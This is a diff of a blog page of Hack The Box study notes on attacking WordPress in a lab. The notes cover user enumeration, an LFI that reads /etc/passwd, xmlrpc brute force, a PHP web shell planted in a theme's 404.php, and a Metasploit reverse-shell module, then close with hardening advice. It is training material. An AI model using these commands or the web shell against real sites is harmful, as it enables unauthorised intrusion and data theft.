 
 HTTP/1.1 301 Moved Permanently
 Server: Apache/2.4.29 (Ubuntu)
 Location: http://blog.inlanefreight.com/wp-content/plugins/mail-masta/
-</code></pre>
+</code></pre></div>
 <p>To speed up enumeration, we could use a tool such as <code>wfuzz</code> or <code>WPScan</code> to automate the process.</p>
-<h2>Directory Indexing</h2>
+<h2 id="directory-indexing">Directory Indexing<a class="anchor" href="#directory-indexing" aria-label="Link to this section">#</a></h2>
 <p>Even if a plugin is deactivated, it may still be accessible, so we can reach its scripts and functions. Deactivating a vulnerable plugin does <strong>not</strong> improve security — it is best practice to remove or update unused plugins.</p>
-<p><a href="images/wordpress/plugin-deactivated3.png" target="_blank" rel="noopener"><img src="images/wordpress/plugin-deactivated3.png" alt="WordPress plugins list showing Mail Masta (deactivated) and Photo Gallery"></a></p>
+<p><a href="images/wordpress/plugin-deactivated3.png" target="_blank" rel="noopener"><img src="images/wordpress/plugin-deactivated3.png" alt="WordPress plugins list showing Mail Masta (deactivated) and Photo Gallery" loading="lazy" decoding="async"></a></p>
 <p>If we browse to the plugins directory, we still have access to the <code>Mail Masta</code> plugin:</p>
-<p><a href="images/wordpress/plugin-mailmasta2.png" target="_blank" rel="noopener"><img src="images/wordpress/plugin-mailmasta2.png" alt="Directory listing of /wp-content/plugins/mail-masta"></a></p>
+<p><a href="images/wordpress/plugin-mailmasta2.png" target="_blank" rel="noopener"><img src="images/wordpress/plugin-mailmasta2.png" alt="Directory listing of /wp-content/plugins/mail-masta" loading="lazy" decoding="async"></a></p>
 <p>We can also view the directory listing with cURL and <code>html2text</code>:</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -s -X GET http://blog.inlanefreight.com/wp-content/plugins/mail-masta/ | html2text
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -s -X GET http://blog.inlanefreight.com/wp-content/plugins/mail-masta/ | html2text</span>
 
 ****** Index of /wp-content/plugins/mail-masta ******
 [[ICO]]       Name                 Last_modified    Size Description
@@ -452,22 +472,22 @@ Location: http://blog.inlanefreight.com/wp-content/plugins/mail-masta/
 [[TXT]]       readme.txt           2020-05-13 18:01 2.2K
 ===========================================================================
      Apache/2.4.29 (Ubuntu) Server at blog.inlanefreight.com Port 80
-</code></pre>
+</code></pre></div>
 <p>This is called <strong>Directory Indexing</strong> — it lets us navigate folders and access files that may contain sensitive information or vulnerable code. It should be disabled on web servers.</p>
-<h2>User Enumeration</h2>
+<h2 id="user-enumeration">User Enumeration<a class="anchor" href="#user-enumeration" aria-label="Link to this section">#</a></h2>
 <p>A list of valid users lets us guess default credentials or brute-force passwords. There are two manual methods.</p>
-<h3>First Method — author ID</h3>
+<h3 id="first-method-author-id">First Method — author ID<a class="anchor" href="#first-method-author-id" aria-label="Link to this section">#</a></h3>
 <p>The <code>admin</code> user is usually assigned user ID <code>1</code>. We can confirm this by specifying the user ID in the <code>author</code> parameter: <code>http://blog.inlanefreight.com/?author=1</code>. If the user exists, the <code>Location</code> header redirects to their profile; if not, we get a <code>404</code>.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -s -I http://blog.inlanefreight.com/?author=1
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -s -I http://blog.inlanefreight.com/?author=1</span>
 
 HTTP/1.1 301 Moved Permanently
 Server: Apache/2.4.29 (Ubuntu)
 X-Redirect-By: WordPress
 Location: http://blog.inlanefreight.com/index.php/author/admin/
-</code></pre>
-<h3>Second Method — JSON endpoint</h3>
+</code></pre></div>
+<h3 id="second-method-json-endpoint">Second Method — JSON endpoint<a class="anchor" href="#second-method-json-endpoint" aria-label="Link to this section">#</a></h3>
 <p>The REST API <code>users</code> endpoint can list users. After WordPress 4.7.1 it only shows whether a user is configured; before that, all users who had published a post were shown by default.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl http://blog.inlanefreight.com/wp-json/wp/v2/users | jq
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl http://blog.inlanefreight.com/wp-json/wp/v2/users | jq</span>
 
 [
   {
@@ -483,10 +503,10 @@ Location: http://blog.inlanefreight.com/index.php/author/admin/
     &lt;SNIP&gt;
   },
 &lt;SNIP&gt;
-</code></pre>
-<h2>Login / xmlrpc</h2>
+</code></pre></div>
+<h2 id="login-xmlrpc">Login / xmlrpc<a class="anchor" href="#login-xmlrpc" aria-label="Link to this section">#</a></h2>
 <p>Once we have a user list, we can brute-force passwords via the login page or <code>xmlrpc.php</code>. A valid <code>xmlrpc</code> POST returns an <code>isAdmin</code> struct; invalid credentials return a <code>403 faultCode</code>.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -X POST -d &quot;&lt;methodCall&gt;&lt;methodName&gt;wp.getUsersBlogs&lt;/methodName&gt;&lt;params&gt;&lt;param&gt;&lt;value&gt;admin&lt;/value&gt;&lt;/param&gt;&lt;param&gt;&lt;value&gt;CORRECT-PASSWORD&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;&quot; http://blog.inlanefreight.com/xmlrpc.php
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -X POST -d &quot;&lt;methodCall&gt;&lt;methodName&gt;wp.getUsersBlogs&lt;/methodName&gt;&lt;params&gt;&lt;param&gt;&lt;value&gt;admin&lt;/value&gt;&lt;/param&gt;&lt;param&gt;&lt;value&gt;CORRECT-PASSWORD&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;&quot; http://blog.inlanefreight.com/xmlrpc.php</span>
 
 &lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
 &lt;methodResponse&gt;
@@ -497,11 +517,11 @@ Location: http://blog.inlanefreight.com/index.php/author/admin/
 &lt;/struct&gt;&lt;/value&gt;
 &lt;/data&gt;&lt;/array&gt;&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;
 &lt;/methodResponse&gt;
-</code></pre>
-<h2>WPScan</h2>
+</code></pre></div>
+<h2 id="wpscan">WPScan<a class="anchor" href="#wpscan" aria-label="Link to this section">#</a></h2>
 <p><a href="https://github.com/wpscanteam/wpscan">WPScan</a> is an automated WordPress scanner and enumeration tool. It determines if themes and plugins are outdated or vulnerable. It is installed by default on Parrot OS, or via <code>gem install wpscan</code>. You can feed it an API token from WPVulnDB (free plan: 50 requests/day) with <code>--api-token</code> to pull in vulnerability data.</p>
 <p>The <code>--enumerate</code> flag enumerates components (plugins <code>ap</code>, themes, users, etc.).</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ wpscan --url http://blog.inlanefreight.com --enumerate --api-token &lt;TOKEN&gt;
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> wpscan --url http://blog.inlanefreight.com --enumerate --api-token &lt;TOKEN&gt;</span>
 
 [+] WordPress version 5.3.2 identified (Latest, released on 2019-12-18).
 [+] WordPress theme in use: twentytwenty
@@ -520,54 +540,54 @@ Location: http://blog.inlanefreight.com/index.php/author/admin/
 [+] admin
 [+] david
 [+] roger
-</code></pre>
-<h2>Exploiting a Vulnerable Plugin (LFI)</h2>
+</code></pre></div>
+<h2 id="exploiting-a-vulnerable-plugin-lfi">Exploiting a Vulnerable Plugin (LFI)<a class="anchor" href="#exploiting-a-vulnerable-plugin-lfi" aria-label="Link to this section">#</a></h2>
 <p>WPScan flagged <code>Mail Masta 1.0</code> as vulnerable to LFI. The <a href="https://www.exploit-db.com/exploits/40290/">exploit</a> states any unauthenticated user can read local files through <code>/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd</code>.</p>
-<p><a href="images/wordpress/WP_lfi.png" target="_blank" rel="noopener"><img src="images/wordpress/WP_lfi.png" alt="/etc/passwd leaked through the Mail Masta LFI"></a></p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl http://blog.inlanefreight.com/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd
+<p><a href="images/wordpress/WP_lfi.png" target="_blank" rel="noopener"><img src="images/wordpress/WP_lfi.png" alt="/etc/passwd leaked through the Mail Masta LFI" loading="lazy" decoding="async"></a></p>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl http://blog.inlanefreight.com/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=/etc/passwd</span>
 
 root:x:0:0:root:/root:/bin/bash
 daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
 www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
 &lt;SNIP&gt;
-</code></pre>
-<h2>Attacking WordPress Users — brute force</h2>
+</code></pre></div>
+<h2 id="attacking-wordpress-users-brute-force">Attacking WordPress Users — brute force<a class="anchor" href="#attacking-wordpress-users-brute-force" aria-label="Link to this section">#</a></h2>
 <p>WPScan can brute-force the login via <code>wp-login</code> or <code>xmlrpc</code>. The <code>xmlrpc</code> method is preferred as it is faster.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ wpscan --password-attack xmlrpc -t 20 -U admin,david -P passwords.txt --url http://blog.inlanefreight.com
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> wpscan --password-attack xmlrpc -t 20 -U admin,david -P passwords.txt --url http://blog.inlanefreight.com</span>
 
 [+] Performing password attack on Xmlrpc against 3 user/s
 [SUCCESS] - admin / sunshine1
 
 [i] Valid Combinations Found:
  | Username: admin, Password: sunshine1
-</code></pre>
-<h2>RCE via the Theme Editor</h2>
+</code></pre></div>
+<h2 id="rce-via-the-theme-editor">RCE via the Theme Editor<a class="anchor" href="#rce-via-the-theme-editor" aria-label="Link to this section">#</a></h2>
 <p>With administrative access, we can modify PHP source to execute system commands. Log in, go to <strong>Appearance → Theme Editor</strong>, and pick an <strong>inactive</strong> theme (to avoid corrupting the live one).</p>
-<p><a href="images/wordpress/Theme-Editor.png" target="_blank" rel="noopener"><img src="images/wordpress/Theme-Editor.png" alt="WordPress Theme Editor"></a></p>
+<p><a href="images/wordpress/Theme-Editor.png" target="_blank" rel="noopener"><img src="images/wordpress/Theme-Editor.png" alt="WordPress Theme Editor" loading="lazy" decoding="async"></a></p>
 <p>The active theme is <code>Transportex</code>, so we edit an unused one such as <code>Twenty Seventeen</code>:</p>
-<p><a href="images/wordpress/Twenty-Seventeen.png" target="_blank" rel="noopener"><img src="images/wordpress/Twenty-Seventeen.png" alt="Selecting the Twenty Seventeen theme"></a></p>
+<p><a href="images/wordpress/Twenty-Seventeen.png" target="_blank" rel="noopener"><img src="images/wordpress/Twenty-Seventeen.png" alt="Selecting the Twenty Seventeen theme" loading="lazy" decoding="async"></a></p>
 <p>Choose a non-critical file such as <code>404.php</code> and add a web shell:</p>
-<pre><code class="language-php">&lt;?php
+<div class="codeblock"><div class="code-head"><span>PHP</span><button class="copy-btn" type="button">Copy</button></div><pre><code class="language-php">&lt;?php
 
 system($_GET[&#39;cmd&#39;]);
 
 /**
  * The template for displaying 404 pages (not found)
 &lt;SNIP&gt;
-</code></pre>
+</code></pre></div>
 <p>Now we can execute commands via the <code>cmd</code> GET parameter:</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ curl -X GET &quot;http://&lt;target&gt;/wp-content/themes/twentyseventeen/404.php?cmd=id&quot;
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> curl -X GET &quot;http://&lt;target&gt;/wp-content/themes/twentyseventeen/404.php?cmd=id&quot;</span>
 
 uid=1000(wp-user) gid=1000(wp-user) groups=1000(wp-user)
-</code></pre>
-<h2>Attacking WordPress with Metasploit</h2>
+</code></pre></div>
+<h2 id="attacking-wordpress-with-metasploit">Attacking WordPress with Metasploit<a class="anchor" href="#attacking-wordpress-with-metasploit" aria-label="Link to this section">#</a></h2>
 <p>With valid admin credentials, the <code>wp_admin_shell_upload</code> module gives a reverse shell automatically.</p>
-<pre><code class="language-shell">msf5 &gt; use exploit/unix/webapp/wp_admin_shell_upload
-msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt; set rhosts blog.inlanefreight.com
-msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt; set username admin
-msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt; set password Winter2020
-msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt; set lhost 10.10.16.8
-msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt; run
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">msf5 &gt;</span><span class="tok-cmd"> use exploit/unix/webapp/wp_admin_shell_upload</span>
+<span class="tok-prompt">msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt;</span><span class="tok-cmd"> set rhosts blog.inlanefreight.com</span>
+<span class="tok-prompt">msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt;</span><span class="tok-cmd"> set username admin</span>
+<span class="tok-prompt">msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt;</span><span class="tok-cmd"> set password Winter2020</span>
+<span class="tok-prompt">msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt;</span><span class="tok-cmd"> set lhost 10.10.16.8</span>
+<span class="tok-prompt">msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt;</span><span class="tok-cmd"> run</span>
 
 [+] Authenticated with WordPress
 [*] Uploading payload...
@@ -575,48 +595,59 @@ msf5 exploit(unix/webapp/wp_admin_shell_upload) &gt; run
 
 meterpreter &gt; getuid
 Server username: www-data (33)
-</code></pre>
-<h2>WordPress Hardening</h2>
+</code></pre></div>
+<h2 id="wordpress-hardening">WordPress Hardening<a class="anchor" href="#wordpress-hardening" aria-label="Link to this section">#</a></h2>
 <p>Best practices for preventing attacks against a WordPress site:</p>
-<h3>Perform Regular Updates</h3>
+<h3 id="perform-regular-updates">Perform Regular Updates<a class="anchor" href="#perform-regular-updates" aria-label="Link to this section">#</a></h3>
 <p>Keep WordPress core, plugins and themes up to date — most flaws are in third-party plugins. You can enable automatic updates in <code>wp-config.php</code>:</p>
-<pre><code class="language-php">define( &#39;WP_AUTO_UPDATE_CORE&#39;, true );
+<div class="codeblock"><div class="code-head"><span>PHP</span><button class="copy-btn" type="button">Copy</button></div><pre><code class="language-php">define( &#39;WP_AUTO_UPDATE_CORE&#39;, true );
 add_filter( &#39;auto_update_plugin&#39;, &#39;__return_true&#39; );
 add_filter( &#39;auto_update_theme&#39;, &#39;__return_true&#39; );
-</code></pre>
-<h3>Plugin and Theme Management</h3>
+</code></pre></div>
+<h3 id="plugin-and-theme-management">Plugin and Theme Management<a class="anchor" href="#plugin-and-theme-management" aria-label="Link to this section">#</a></h3>
 <p>Only install trusted themes/plugins from WordPress.org. Check reviews, install count and last-update date. Routinely audit and remove any unused themes and plugins.</p>
-<h3>Enhance WordPress Security</h3>
+<h3 id="enhance-wordpress-security">Enhance WordPress Security<a class="anchor" href="#enhance-wordpress-security" aria-label="Link to this section">#</a></h3>
 <p>Several security plugins act as a WAF, malware scanner, activity auditor and brute-force protector:</p>
 <ul>
 <li><strong>Sucuri Security</strong> — security activity auditing, file integrity monitoring, remote malware scanning, blacklist monitoring.</li>
 <li><strong>iThemes Security</strong> — 2FA, security keys/salts, Google reCAPTCHA, user action logging.</li>
 <li><strong>Wordfence Security</strong> — endpoint firewall + malware scanner; premium adds real-time rules and IP blacklisting.</li>
 </ul>
-<h3>User Management</h3>
+<h3 id="user-management">User Management<a class="anchor" href="#user-management" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>Disable the standard <code>admin</code> user; create accounts with hard-to-guess usernames.</li>
 <li>Enforce strong passwords and 2FA for all users.</li>
 <li>Restrict access based on least privilege, and periodically audit user rights.</li>
 </ul>
-<h3>Configuration Management</h3>
+<h3 id="configuration-management">Configuration Management<a class="anchor" href="#configuration-management" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>Install a plugin that disallows user enumeration.</li>
 <li>Limit login attempts to prevent brute-forcing.</li>
 <li>Rename or relocate the <code>wp-login.php</code> page, or restrict it to certain IPs.</li>
 </ul>
 
-    </article>
+        </article>
+      <footer class="doc-foot">
+        <p class="doc-tags">Topics: <span>htb</span><span>web</span><span>wordpress</span><span>cms</span><span>wpscan</span><span>lfi</span><span>rce</span><span>enumeration</span></p>
 
-  <nav class="series">
-    <p class="prompt">$ ls ~/series/web-attacks</p>
-    <ul>
-      <li class="current">Hacking WordPress &lt;- you are here</li>
-    </ul>
-  </nav>
-
-  </main>
-
-  <script src="/post.js?v=f8c0f41403"></script>
+      </footer>
+      </div>
+    </main>
+  </div>
+  <footer class="site-footer">
+    <div class="site-footer-inner">
+      <div class="footer-id">
+        <strong>Aymane Elouafi</strong>
+        <p>Cybersecurity Engineer. Notes, write-ups and live projects on offensive and defensive security.</p>
+      </div>
+      <nav class="footer-links" aria-label="Elsewhere">
+        <a href="https://github.com/aymane-elouafi" target="_blank" rel="noopener">GitHub</a>
+        <a href="https://www.linkedin.com/in/aymane-elouafi" target="_blank" rel="noopener">LinkedIn</a>
+        <a href="https://profile.hackthebox.com/profile/019fc7ef-cecd-73b9-839f-3b4b881896dc" target="_blank" rel="noopener">Hack The Box</a>
+      </nav>
+      <p class="footer-fine">© 2026 Aymane Elouafi. Written in Markdown, built with a small Node script, synced from GitHub.</p>
+    </div>
+  </footer>
+  <script src="/post.js?v=62364b4f85"></script>
 </body>
 </html>
